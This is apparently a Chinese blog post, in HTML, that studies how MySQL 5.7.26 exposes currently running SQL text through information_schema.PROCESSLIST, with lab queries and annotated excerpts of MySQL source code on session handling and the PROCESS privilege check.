+<p>这些是理解 SQLSnoop 的理论基础</p>
+<p><strong>实验环境：MySQL 5.7.26</strong></p>
+<p>重点关注以下系统数据库：</p>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>information_schema</td>
+<td>数据库元数据与状态信息</td>
+</tr>
+<tr>
+<td>performance_schema</td>
+<td>数据库性能监控</td>
+</tr>
+<tr>
+<td>mysql</td>
+<td>数据库系统与权限信息</td>
+</tr>
+<tr>
+<td>sys</td>
+<td>性能诊断视图</td>
+</tr>
+</tbody></table>
+<h3 id="认识-Process-List"><a href="#认识-Process-List" class="headerlink" title="认识 Process List"></a>认识 Process List</h3><p>执行 <code>DESC information_schema.PROCESSLIST;</code></p>
+<p>这是 MySQL 提供的数据库运行状态信息表。其主要字段如下：</p>
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>ID</td>
+<td>数据库连接编号</td>
+</tr>
+<tr>
+<td>USER</td>
+<td>数据库用户</td>
+</tr>
+<tr>
+<td>HOST</td>
+<td>客户端来源</td>
+</tr>
+<tr>
+<td>DB</td>
+<td>当前使用的数据库</td>
+</tr>
+<tr>
+<td>COMMAND</td>
+<td>当前命令类型</td>
+</tr>
+<tr>
+<td>TIME</td>
+<td>处于当前状态的时间</td>
+</tr>
+<tr>
+<td>STATE</td>
+<td>当前执行状态</td>
+</tr>
+<tr>
+<td>INFO</td>
+<td>当前正在执行的 SQL 语句文本</td>
+</tr>
+</tbody></table>
+<p>其中，<code>INFO</code> 是我们理解 SQLSnoop 原理的重要字段</p>
+<p><img src="https://pic1.imgdb.cn/i/035Jlaf7t40rHCkdC2Nfqc.png" alt="pasted_1798043392831_21c5jn.png"></p>
+<h3 id="验证连接与运行时信息的关系"><a href="#验证连接与运行时信息的关系" class="headerlink" title="验证连接与运行时信息的关系"></a>验证连接与运行时信息的关系</h3><p>首先获取当前数据库连接的编号：<code>SELECT CONNECTION_ID();</code></p>
+<p><img src="https://pic1.imgdb.cn/i/035JliOkBykWV43TMBXR6n.png" alt="pasted_1798043697756_2jq0r8.png"></p>
+<p>随后查询当前实验连接自身的状态</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> ID, <span class="keyword">USER</span>, COMMAND, <span class="type">TIME</span>, STATE, INFO</span><br><span class="line"><span class="keyword">FROM</span> information_schema.PROCESSLIST</span><br><span class="line"><span class="keyword">WHERE</span> ID <span class="operator">=</span> CONNECTION_ID();</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>实际结果</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>ID</td>
+<td>2</td>
+<td>当前数据库连接编号</td>
+</tr>
+<tr>
+<td>USER</td>
+<td>root</td>
+<td>当前数据库用户</td>
+</tr>
+<tr>
+<td>COMMAND</td>
+<td>Query</td>
+<td>正在执行查询命令</td>
+</tr>
+<tr>
+<td>TIME</td>
+<td>0</td>
+<td>处于当前状态的时间不足1秒</td>
+</tr>
+<tr>
+<td>STATE</td>
+<td>executing</td>
+<td>当前处于执行状态</td>
+</tr>
+<tr>
+<td>INFO</td>
+<td>SELECT ID, USER…</td>
+<td>当前正在执行的 SQL 语句文本</td>
+</tr>
+</tbody></table>
+<p><strong>这里已经成功验证了 SQLSnoop 所依赖的一个基础机制：MySQL 在执行 SQL 语句的过程中，会维护对应的运行状态和 SQL 文本信息</strong></p>
+<h3 id="实验结论"><a href="#实验结论" class="headerlink" title="实验结论"></a>实验结论</h3><p>在 MySQL 5.7.26 环境下，通过查询 <code>INFORMATION_SCHEMA.PROCESSLIST</code> 中当前数据库连接对应的记录，发现 <code>INFO</code> 字段包含正在执行的 SQL 语句文本。实验表明，MySQL 除了维护持久化业务数据以外，还提供了 SQL 执行过程中的运行时状态信息</p>
+<p>这为进一步研究数据库瞬态信息暴露及 SQLSnoop 技术提供了机制层面的实验基础</p>
+<h2 id="Process-List-的生命周期"><a href="#Process-List-的生命周期" class="headerlink" title="Process List 的生命周期"></a>Process List 的生命周期</h2><p>现在我们已经知道 SQL 文本会出现在 <code>INFO</code> 字段中，接下来需要研究：</p>
+<ul>
+<li><p>数据库连接空闲时，PROCESSLIST 记录是否仍然存在？</p>
+</li>
+<li><p><code>COMMAND</code> 和 <code>STATE</code> 会发生什么变化？</p>
+</li>
+<li><p>SQL 执行结束后，<code>INFO</code> 是否变为 <code>NULL</code>？</p>
+</li>
+</ul>
+<p>打开两个本地 MySQL 实验终端：</p>
+<ul>
+<li><p>终端 A：查询自己的连接编号后保持空闲</p>
+</li>
+<li><p>终端 B： 假设终端 A 的连接编号为 2，通过管理员会话检查该测试连接的状态元数据</p>
+</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>实际结果</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>ID</td>
+<td>2</td>
+<td>终端 A 的连接编号</td>
+</tr>
+<tr>
+<td>COMMAND</td>
+<td>Sleep</td>
+<td>连接处于空闲状态</td>
+</tr>
+<tr>
+<td>TIME</td>
+<td>79</td>
+<td>已处于当前状态79秒</td>
+</tr>
+<tr>
+<td>STATE</td>
+<td>空白</td>
+<td>没有正在执行的语句状态</td>
+</tr>
+<tr>
+<td>info_is_null</td>
+<td>1</td>
+<td>INFO 字段为 NULL</td>
+</tr>
+</tbody></table>
+<p><img src="https://pic1.imgdb.cn/i/035Jm0UtIn5AiOAftMh9BM.png" alt="pasted_1798044411254_99k9i4.png"></p>
+<p><strong>这个结果验证了 MySQL 连接的生命周期与 SQL 语句的生命周期是不同的</strong></p>
+<h3 id="两次实验对比"><a href="#两次实验对比" class="headerlink" title="两次实验对比"></a>两次实验对比</h3><table>
+<thead>
+<tr>
+<th>字段</th>
+<th>第一次：执行查询</th>
+<th>第二次：连接空闲</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>ID</td>
+<td>2</td>
+<td>2</td>
+</tr>
+<tr>
+<td>COMMAND</td>
+<td>Query</td>
+<td>Sleep</td>
+</tr>
+<tr>
+<td>TIME</td>
+<td>0</td>
+<td>79</td>
+</tr>
+<tr>
+<td>STATE</td>
+<td>executing</td>
+<td>空白</td>
+</tr>
+<tr>
+<td>INFO</td>
+<td>SQL 语句文本</td>
+<td>NULL</td>
+</tr>
+</tbody></table>
+<p><img src="https://pic1.imgdb.cn/i/035Jm3yPCEvjlj1TD7losm.png" alt="pasted_1798044548955_ogcl9b.png"></p>
+<p>这说明：</p>
+<ul>
+<li><p>数据库连接可以持续存在</p>
+</li>
+<li><p>SQL 语句的执行属于连接生命周期中的一个阶段</p>
+</li>
+<li><p>当前语句执行完成后，连接可以重新进入空闲状态</p>
+</li>
+<li><p>本次观测中，空闲连接的 <code>INFO</code> 字段已经恢复为 <code>NULL</code></p>
+</li>
+</ul>
+<h3 id="瞬态信息"><a href="#瞬态信息" class="headerlink" title="瞬态信息"></a>瞬态信息</h3><p>这就是 SQLSnoop 研究中一个非常重要的概念：瞬态信息（Transient Information）</p>
+<p>SQL 文本可能在执行期间存在于运行时监控信息中，但不会因为连接仍然存在，就始终保留在 PROCESSLIST 的 <code>INFO</code> 字段中</p>
+<p>因此，我们不能将 PROCESSLIST 简单理解为 SQL 历史记录表</p>
+<h3 id="实验结论-1"><a href="#实验结论-1" class="headerlink" title="实验结论"></a>实验结论</h3><p>在 MySQL 5.7.26 中，通过两个独立的本地实验会话对 PROCESSLIST 进行状态观测，发现 SQL 语句执行期间，<code>COMMAND</code> 为 <code>Query</code>，<code>INFO</code> 字段可以包含正在执行的 SQL 文本</p>
+<p>当连接进入 Sleep 状态后，<code>INFO</code> 字段为 <code>NULL</code></p>
+<p>实验结果表明，数据库连接生命周期与 SQL 语句运行时信息生命周期相互区别，为 SQLSnoop 所关注的瞬态信息安全问题提供了基础实验依据</p>
+<h2 id="MySQL-5-7-26-PROCESSLIST-源码分析"><a href="#MySQL-5-7-26-PROCESSLIST-源码分析" class="headerlink" title="MySQL 5.7.26 PROCESSLIST 源码分析"></a>MySQL 5.7.26 PROCESSLIST 源码分析</h2><h3 id="系统表注册机制"><a href="#系统表注册机制" class="headerlink" title="系统表注册机制"></a>系统表注册机制</h3><p>文件：<code>sql/sql_show.cc</code></p>
+<p>行号：9032—9033</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">&#123;<span class="string">&quot;PROCESSLIST&quot;</span>, processlist_fields_info, create_schema_table,</span><br><span class="line"> fill_schema_processlist, make_old_format, <span class="number">0</span>, <span class="number">-1</span>, <span class="number">-1</span>, <span class="number">0</span>, <span class="number">0</span>&#125;,</span><br></pre></td></tr></table></figure>
+
+<p>这是一个系统表注册项，将 PROCESSLIST 的表名、字段定义、创建函数和数据填充函数关联起来</p>
+<table>
+<thead>
+<tr>
+<th>成员</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>PROCESSLIST</td>
+<td>系统表名称</td>
+</tr>
+<tr>
+<td>processlist_fields_info</td>
+<td>表字段定义</td>
+</tr>
+<tr>
+<td>create_schema_table</td>
+<td>创建内部系统表查询结构</td>
+</tr>
+<tr>
+<td>fill_schema_processlist</td>
+<td>填充系统表数据</td>
+</tr>
+<tr>
+<td>make_old_format</td>
+<td>与旧式 SHOW 输出格式相关</td>
+</tr>
+</tbody></table>
+<p><img src="https://pic1.imgdb.cn/i/035JmGeuXsgMqw06xs5eTu.png" alt="pasted_1798045049413_uxo9ax.png"></p>
+<p>这进一步支持我们之前的实验判断：<strong>PROCESSLIST 并非普通的持久化业务表，而是由 MySQL 内部机制提供运行状态数据的系统表</strong></p>
+<p><strong>接下来分析真正的数据填充函数</strong></p>
+<p>我们需要弄清楚：</p>
+<ul>
+<li><p>它从哪里获取数据库会话信息？</p>
+</li>
+<li><p>如何将会话状态组织成表记录？</p>
+</li>
+<li><p>在生成记录前如何进行权限判断？</p>
+</li>
+<li><p>返回的数据与 THD 对象之间是什么关系？</p>
+</li>
+</ul>
+<h3 id="核心数据生成"><a href="#核心数据生成" class="headerlink" title="核心数据生成"></a>核心数据生成</h3><p>文件：<code>sql/sql_show.cc</code></p>
+<p>行号：2543—2553</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="function"><span class="type">int</span> <span class="title">fill_schema_processlist</span><span class="params">(</span></span></span><br><span class="line"><span class="params"><span class="function">    THD* thd,   <span class="comment">// 表示发起当前查询的会话上下文</span></span></span></span><br><span class="line"><span class="params"><span class="function">                <span class="comment">// 例如，前面实验中的终端 B 查询 PROCESSLIST 时，传入的 thd 就与终端 B 的数据库会话相关</span></span></span></span><br><span class="line"><span class="params"><span class="function">    TABLE_LIST* tables,</span></span></span><br><span class="line"><span class="params"><span class="function">    Item* cond</span></span></span><br><span class="line"><span class="params"><span class="function">)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="built_in">DBUG_ENTER</span>(<span class="string">&quot;fill_schema_processlist&quot;</span>);</span><br><span class="line"></span><br><span class="line">    <span class="comment">// 这里创建了一个名为 fill_process_list 的局部对象</span></span><br><span class="line">    <span class="comment">// 它是 PROCESSLIST 数据填充过程中的回调对象，构造时接收：当前客户端的 THD、要填充的系统表相关信息</span></span><br><span class="line">    <span class="function">Fill_process_list <span class="title">fill_process_list</span><span class="params">(thd, tables)</span></span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (!thd-&gt;killed)</span><br><span class="line">    &#123;</span><br><span class="line">        <span class="comment">// get_instance()	获取全局 THD 管理器实例</span></span><br><span class="line">        <span class="comment">// do_for_all_thd_copy()	通过管理器遍历相关 THD 对象并调用回调</span></span><br><span class="line">        <span class="comment">// &amp;fill_process_list	传入执行数据填充操作的回调对象</span></span><br><span class="line">        Global_THD_manager::<span class="built_in">get_instance</span>()</span><br><span class="line">            -&gt;<span class="built_in">do_for_all_thd_copy</span>(&amp;fill_process_list);</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="built_in">DBUG_RETURN</span>(<span class="number">0</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>通过分析 MySQL 5.7.26 中的 <code>fill_schema_processlist()</code> 函数，可以发现，当客户端查询 <code>INFORMATION_SCHEMA.PROCESSLIST</code> 时，MySQL 创建 <code>Fill_process_list</code> 回调对象，并调用 <code>Global_THD_manager</code> 中的会话遍历机制处理运行时状态信息</p>
+<p>这说明 PROCESSLIST 的数据生成依赖于 MySQL 内部的会话管理机制，而非直接读取某张持久化业务表</p>
+<p><img src="https://pic1.imgdb.cn/i/035JmPXtflWs4l3w2b9yXb.png" alt="pasted_1798045399679_ooftvx.png"></p>
+<h3 id="Fill-process-list-类的结构"><a href="#Fill-process-list-类的结构" class="headerlink" title="Fill_process_list 类的结构"></a>Fill_process_list 类的结构</h3><p>源码：<code>sql/sql_show.cc:2406</code></p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">Fill_process_list</span> : <span class="keyword">public</span> Do_THD_Impl</span><br><span class="line">&#123;</span><br><span class="line"><span class="keyword">private</span>:</span><br><span class="line">    THD *m_client_thd;  <span class="comment">// 发起 PROCESSLIST 查询的客户端会话</span></span><br><span class="line">    TABLE_LIST *m_tables;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span>:</span><br><span class="line">    <span class="built_in">Fill_process_list</span>(</span><br><span class="line">        THD *thd_value,</span><br><span class="line">        TABLE_LIST *tables_value</span><br><span class="line">    ) :</span><br><span class="line">        <span class="built_in">m_client_thd</span>(thd_value),</span><br><span class="line">        <span class="built_in">m_tables</span>(tables_value) &#123;&#125;   <span class="comment">// 用于生成查询结果的系统表结构</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">// virtual = 这是继承基类 Do_THD_Impl 的虚函数重写，方便通过基类指针统一调用</span></span><br><span class="line">    <span class="comment">// operator() = 重载 () 运算符，所以 Fill_process_list 的对象可以像函数一样被调用</span></span><br><span class="line">    <span class="comment">// inspect_thd = 当前正在被遍历的那个会话</span></span><br><span class="line">    <span class="function"><span class="keyword">virtual</span> <span class="type">void</span> <span class="title">operator</span><span class="params">()</span><span class="params">(THD *inspect_thd)</span></span></span><br><span class="line"><span class="function">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="https://pic1.imgdb.cn/i/035JmXLPF9cz7yHBOIgoGo.png" alt="pasted_1798045706778_lnyiys.png"></p>
+<p>我们后续需要研究：</p>
+<ul>
+<li><p>查询条件由哪一层处理？</p>
+</li>
+<li><p>系统表生成记录与 SQL 查询条件过滤之间是什么关系？</p>
+</li>
+<li><p>会话遍历与权限检查分别由哪些组件负责？</p>
+</li>
+</ul>
+<h3 id="访问权限判断机制"><a href="#访问权限判断机制" class="headerlink" title="访问权限判断机制"></a>访问权限判断机制</h3><h4 id="获取安全上下文"><a href="#获取安全上下文" class="headerlink" title="获取安全上下文"></a>获取安全上下文</h4><p>源码第 2420 行：</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 结果存到 inspect_sctx</span></span><br><span class="line">Security_context *inspect_sctx =</span><br><span class="line">    <span class="comment">// inspect_thd-&gt;security_context()：从当前被遍历的会话（THD）里取出它的安全上下文</span></span><br><span class="line">    inspect_thd-&gt;<span class="built_in">security_context</span>();</span><br></pre></td></tr></table></figure>
+
+<p><code>Security_context</code> 表示数据库会话关联的安全上下文，其中包含用户名、主机及权限相关信息</p>
+<p>紧接着获取被检查会话的身份信息</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">LEX_CSTRING inspect_sctx_user = inspect_sctx-&gt;<span class="built_in">user</span>();</span><br><span class="line"></span><br><span class="line">LEX_CSTRING inspect_sctx_host = inspect_sctx-&gt;<span class="built_in">host</span>();</span><br><span class="line"></span><br><span class="line">LEX_CSTRING inspect_sctx_host_or_ip =</span><br><span class="line">    inspect_sctx-&gt;<span class="built_in">host_or_ip</span>();</span><br></pre></td></tr></table></figure>
+
+<p>这说明 PROCESSLIST 中的用户信息来自数据库内部维护的安全上下文</p>
+<h4 id="检查-PROCESS-权限"><a href="#检查-PROCESS-权限" class="headerlink" title="检查 PROCESS 权限"></a>检查 PROCESS 权限</h4><p>源码第 2424—2428 行</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 取出发起查询的客户端自己的用户名</span></span><br><span class="line"><span class="type">const</span> <span class="type">char</span>* client_priv_user =</span><br><span class="line">    m_client_thd-&gt;<span class="built_in">security_context</span>()-&gt;<span class="built_in">priv_user</span>().str;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 检查这个客户端有没有 PROCESS 权限</span></span><br><span class="line"><span class="type">const</span> <span class="type">char</span> *user =</span><br><span class="line">    m_client_thd-&gt;<span class="built_in">security_context</span>()-&gt;<span class="built_in">check_access</span>(PROCESS_ACL)</span><br><span class="line">        ? NullS</span><br><span class="line">        : client_priv_user;</span><br></pre></td></tr></table></figure>
+
+<p>这一段使用了 C++ 三元运算符，根据查询发起者的 PROCESS 权限设置后续筛选所使用的用户名条件</p>
+<p>因此，PROCESSLIST 的访问控制并不是仅通过 SQL 表级权限完成的，而是在系统表数据生成过程中显式检查安全上下文</p>
+<h4 id="会话记录过滤"><a href="#会话记录过滤" class="headerlink" title="会话记录过滤"></a>会话记录过滤</h4><p>源码第 2430—2434 行，这段代码负责判断当前被检查的会话是否应当进入查询结果</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (</span><br><span class="line">    (!inspect_thd-&gt;<span class="built_in">get_protocol</span>()-&gt;<span class="built_in">connection_alive</span>() &amp;&amp;</span><br><span class="line">     !inspect_thd-&gt;system_thread)</span><br><span class="line">    ||</span><br><span class="line">    (user &amp;&amp;</span><br><span class="line">     (inspect_thd-&gt;system_thread ||</span><br><span class="line">      !inspect_sctx_user.str ||</span><br><span class="line">      <span class="built_in">strcmp</span>(inspect_sctx_user.str, user)))</span><br><span class="line">)</span><br><span class="line">    <span class="keyword">return</span>;</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>判断项</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>connection_alive()</td>
+<td>检查连接状态</td>
+</tr>
+<tr>
+<td>system_thread</td>
+<td>判断是否为系统线程</td>
+</tr>
+<tr>
+<td>inspect_sctx_user.str</td>
+<td>检查是否存在对应的用户信息</td>
+</tr>
+<tr>
+<td>strcmp()</td>
+<td>进行用户名比较</td>
+</tr>
+<tr>
+<td>return</td>
+<td>跳过不符合条件的会话记录</td>
+</tr>
+</tbody></table>
+<h3 id="PROCESSLIST-字段如何生成"><a href="#PROCESSLIST-字段如何生成" class="headerlink" title="PROCESSLIST 字段如何生成"></a>PROCESSLIST 字段如何生成</h3><p>权限检查结束后，开始执行表记录填充操作</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 从 m_tables 里取出真正的结果表对象</span></span><br><span class="line">TABLE *table = m_tables-&gt;table;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 把表的记录缓冲区重置为默认值</span></span><br><span class="line"><span class="built_in">restore_record</span>(table, s-&gt;default_values);</span><br></pre></td></tr></table></figure>
+
+<h4 id="INFO-字段"><a href="#INFO-字段" class="headerlink" title="INFO 字段"></a>INFO 字段</h4><p>位于 <code>sql/sql_show.cc</code>，省略插件会话的特殊处理分支后，核心逻辑如下</p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/* INFO */</span></span><br><span class="line"><span class="comment">// 因为要读别的线程的查询语句，而那个线程可能正在改它，所以加锁保护，防止读到一半数据被改乱</span></span><br><span class="line"><span class="built_in">mysql_mutex_lock</span>(&amp;inspect_thd-&gt;LOCK_thd_query);</span><br><span class="line"></span><br><span class="line">&#123;</span><br><span class="line">    <span class="type">const</span> <span class="type">char</span> *query_str = inspect_thd-&gt;<span class="built_in">query</span>().str;   <span class="comment">// 取当前 SQL 语句</span></span><br><span class="line">    <span class="type">size_t</span> query_length = inspect_thd-&gt;<span class="built_in">query</span>().length; <span class="comment">// 取长度</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (query_str)  <span class="comment">// 有正在执行的语句才填</span></span><br><span class="line">    &#123;</span><br><span class="line">        <span class="type">const</span> <span class="type">size_t</span> width = <span class="built_in">min</span>(PROCESS_LIST_INFO_WIDTH, query_length);</span><br><span class="line">        <span class="comment">// 最多显示 PROCESS_LIST_INFO_WIDTH（默认 100）个字符，太长就截断</span></span><br><span class="line"></span><br><span class="line">        table-&gt;field[<span class="number">7</span>]-&gt;<span class="built_in">store</span>(query_str, width, inspect_thd-&gt;<span class="built_in">charset</span>());</span><br><span class="line">        <span class="comment">// 用该会话的字符集，把语句写进第 7 个字段</span></span><br><span class="line"></span><br><span class="line">        table-&gt;field[<span class="number">7</span>]-&gt;<span class="built_in">set_notnull</span>();</span><br><span class="line">        <span class="comment">// 标记这个字段非 NULL</span></span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="built_in">mysql_mutex_unlock</span>(&amp;inspect_thd-&gt;LOCK_thd_query);</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://pic1.imgdb.cn/i/035JnMBxyC1adVVnTh34ne.png" alt="pasted_1798047712117_ed8hdd.png"></p>
+<p>至此，我们已经从源码层面确认，PROCESSLIST 的 INFO 字段与数据库内部维护的运行时查询数据直接相关</p>
+<p>SQLSnoop 关注的正是这类运行时信息的安全属性，而不是传统的持久化数据查询或密码哈希逆向问题</p>
+<p>不过，仅凭当前代码仍然不能确定：</p>
+<ul>
+<li>原始 SQL 文本在整个执行流程的哪个阶段进入 THD</li>
+<li>SQL 文本在什么时候被替换或清理</li>
+<li>不同类型语句是否采用完全相同的文本维护路径</li>
+<li>是否存在额外的敏感信息重写机制</li>
+</ul>
+<p>这些才是接下来值得深入分析的内容</p>
+<h3 id="SQL-文本读取机制：THD-query"><a href="#SQL-文本读取机制：THD-query" class="headerlink" title="SQL 文本读取机制：THD::query()"></a>SQL 文本读取机制：<code>THD::query()</code></h3><p>源码：<code>sql/sql_class.h:4337—4344</code></p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 读别的线程的 SQL 必须先加锁，这个方法在调试版里会强制检查你有没有加锁</span></span><br><span class="line"><span class="function"><span class="type">const</span> LEX_CSTRING &amp;<span class="title">query</span><span class="params">()</span> <span class="type">const</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line"><span class="meta">#<span class="keyword">ifndef</span> DBUG_OFF</span></span><br><span class="line">    <span class="keyword">if</span> (current_thd != <span class="keyword">this</span>)</span><br><span class="line">        <span class="built_in">mysql_mutex_assert_owner</span>(&amp;LOCK_thd_query);</span><br><span class="line"><span class="meta">#<span class="keyword">endif</span></span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> m_query_string;  <span class="comment">// 该会话正在执行的 SQL</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>它证明 <code>query()</code> 并没有重新解析 SQL，也没有查询数据库日志，而是直接返回 <code>THD</code> 对象内部维护的 <code>m_query_string</code> 成员的常量引用</p>
+<p>可以确认，<code>PROCESSLIST.INFO</code> 的文本来源正是 <code>m_query_string</code></p>
+<h3 id="SQL-文本写入机制：THD-set-query"><a href="#SQL-文本写入机制：THD-set-query" class="headerlink" title="SQL 文本写入机制：THD::set_query()"></a>SQL 文本写入机制：<code>THD::set_query()</code></h3><p>源码：<code>sql/sql_class.cc:4351—4361</code></p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="function"><span class="type">void</span> <span class="title">THD::set_query</span><span class="params">(<span class="type">const</span> LEX_CSTRING&amp; query_arg)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="comment">// 断言：只有自己线程能改自己的查询</span></span><br><span class="line">    <span class="built_in">DBUG_ASSERT</span>(<span class="keyword">this</span> == current_thd);</span><br><span class="line"></span><br><span class="line">    <span class="built_in">mysql_mutex_lock</span>(&amp;LOCK_thd_query);</span><br><span class="line"></span><br><span class="line">    m_query_string = query_arg;</span><br><span class="line"></span><br><span class="line">    <span class="built_in">mysql_mutex_unlock</span>(&amp;LOCK_thd_query);</span><br><span class="line"></span><br><span class="line"><span class="meta">#<span class="keyword">ifdef</span> HAVE_PSI_THREAD_INTERFACE</span></span><br><span class="line">    <span class="built_in">PSI_THREAD_CALL</span>(set_thread_info)(</span><br><span class="line">        query_arg.str,</span><br><span class="line">        query_arg.length</span><br><span class="line">    );</span><br><span class="line"><span class="meta">#<span class="keyword">endif</span></span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>加锁写入当前 SQL；顺手告诉 Performance Schema。和 <code>query()</code> 是”一写一读、共用一把锁”的关系</p>
+<p><img src="https://pic1.imgdb.cn/i/035JnOxluYyhBkwl9VwoyF.png" alt="pasted_1798047821552_govvjk.png"></p>
+<h3 id="Performance-Schema-相关机制"><a href="#Performance-Schema-相关机制" class="headerlink" title="Performance Schema 相关机制"></a>Performance Schema 相关机制</h3><p>PSI 即 Performance Schema Instrumentation（性能模式插桩接口）</p>
+<p>这说明在启用相应编译接口的情况下，MySQL 5.7.26 更新 THD 查询文本的同时，还会调用性能监控相关接口</p>
+<p>这为后续研究传统 PROCESSLIST 与 Performance Schema 中的语句监控信息之间的关系提供了源码依据</p>
+<p>目前已经解决了三个核心问题</p>
+<table>
+<thead>
+<tr>
+<th>研究问题</th>
+<th>源码结论</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>INFO 字段的数据来源是什么？</td>
+<td>THD 内部的 <code>m_query_string</code></td>
+</tr>
+<tr>
+<td>查询文本如何读取？</td>
+<td>通过 <code>THD::query()</code></td>
+</tr>
+<tr>
+<td>查询文本如何更新？</td>
+<td>通过 <code>THD::set_query()</code></td>
+</tr>
+</tbody></table>
+<p>这里还存在一个尚未解决的核心问题：</p>
+<p><strong>MySQL 在 SQL 请求处理流程的什么阶段调用</strong> <code>set_query()</code><strong>，以及当前 SQL 文本何时结束其生命周期？</strong></p>
